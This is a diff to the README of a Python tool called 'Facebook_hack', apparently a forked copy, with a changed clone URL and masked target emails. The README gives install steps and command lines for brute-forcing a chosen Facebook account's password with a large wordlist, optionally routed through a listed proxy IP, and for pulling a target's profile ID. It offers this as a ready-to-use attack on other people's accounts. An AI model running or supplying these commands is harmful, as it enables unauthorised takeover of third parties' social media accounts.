@@ -1,4 +1,4 @@
-# Facebook_hack
+##Facebook_hack
 ## Language is used to Make this tool
 - Python
   
@@ -17,7 +17,7 @@ apt update && apt upgrade -y
 apt install git -y
 ```
 ```bash
-git clone https://github.com/hackerxphantom/Facebook_hack.git
+git clone https://github.com/andryan87/Facebook_hack-Master.git
 ```
 ```bash
 cd Facebook_hack
@@ -34,14 +34,14 @@ python facebook_hack.py
   
   - **Brute Force On Facebook Account Without proxy**:
   
-  * **Command**: python facebook_hack.py -t victim@gmail.com -w 10MPASS.txt
+  * **Command**: python facebook_hack.py -t ******0@gmail.com -w 10MPASS.txt
   
   - **Brute Force On Facebook Account With Proxy**:
    
-    * **Command**: python facebook_hack.py -t victim@gmail.com -w 10MPASS.txt -p 144.217.101.245:3129
+    * **Command**: python facebook_hack.py -t *******@gmail.com -w 10MPASS.txt -p 144.217.101.245:3129
     
     - **Get Target Facebook Profile ID**:
   
    
-    * **Command**: python facebook_hack.py -g https://www.facebook.com/zuck
+    * **Command**: python facebook_hack.py -g https://www.facebook.com/******
   
